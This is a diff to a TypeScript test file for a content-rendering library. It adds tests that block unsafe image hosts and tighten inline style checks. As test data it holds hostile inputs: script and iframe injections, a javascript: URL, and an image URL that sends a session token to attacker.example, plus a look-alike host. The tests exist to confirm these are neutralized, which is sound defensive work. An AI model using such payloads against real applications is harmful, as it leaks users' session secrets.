@@ -30,7 +30,10 @@ function assertSafeDom(container: HTMLElement) {
         expect(isSafeUrl(attribute.value), `unsafe ${name}=${attribute.value}`).toBe(true);
       }
       if (name === "style") {
-        expect(attribute.value).toMatch(/^((fill|stroke|background): var\(--bq-chart-\d\);\s*)+$/);
+        // Only the library's own computed styles: chart colors, progress widths, image ratios.
+        expect(attribute.value).toMatch(
+          /^((fill|stroke|background): var\(--bq-chart-\d\);\s*|width: \d{1,3}%;\s*|aspect-ratio: \d{1,4} \/ \d{1,4};\s*)+$/,
+        );
       }
     }
   }
@@ -172,9 +175,41 @@ describe("security: malicious payloads are neutralized", () => {
       { type: "html", html: "<script>alert(1)</script>" },
       { type: "iframe", src: "https://evil.example" },
       { type: "script", code: "alert(1)" },
-      { type: "image", src: "javascript:alert(1)" },
+      { type: "image", src: "javascript:alert(1)", alt: "x" },
     ]);
-    expect(errors.filter((e) => e.code === "UNKNOWN_BLOCK")).toHaveLength(4);
+    expect(errors.filter((e) => e.code === "UNKNOWN_BLOCK")).toHaveLength(3);
+    // "image" is a real block, but only https URLs are valid.
+    expect(errors.filter((e) => e.code === "INVALID_BLOCK")).toHaveLength(1);
+  });
+
+  it("only loads images from hosts the app allows", () => {
+    const exfiltration = {
+      type: "image",
+      src: "https://attacker.example/pixel.png?secret=session-token",
+      alt: "Chart",
+    };
+    const blocked = renderHostile([exfiltration]);
+    expect(blocked.container.querySelector("img")).toBeNull();
+    expect(blocked.container).toHaveTextContent("Image from attacker.example was not loaded.");
+
+    const { container } = render(
+      <BlockQuilt
+        imageHosts={["images.example.com", "*.cdn.example.com"]}
+        blocks={[
+          { type: "image", src: "https://images.example.com/a.png", alt: "A" },
+          { type: "image", src: "https://eu.cdn.example.com/b.png", alt: "B" },
+          { type: "image", src: "https://cdn.example.com.attacker.example/c.png", alt: "C" },
+          { type: "image", src: "http://images.example.com/d.png", alt: "D" },
+        ]}
+      />,
+    );
+    const loaded = [...container.querySelectorAll("img")];
+    expect(loaded.map((img) => img.getAttribute("alt"))).toEqual(["A", "B"]);
+    for (const img of loaded) expect(img).toHaveAttribute("referrerpolicy", "no-referrer");
+    // <img> is expected here (allowed hosts); nothing else that loads or runs code is.
+    expect(container.querySelectorAll("script, iframe, object, embed, style, link")).toHaveLength(
+      0,
+    );
   });
 
   it("does not let model text become CSS selectors or DOM ids", () => {
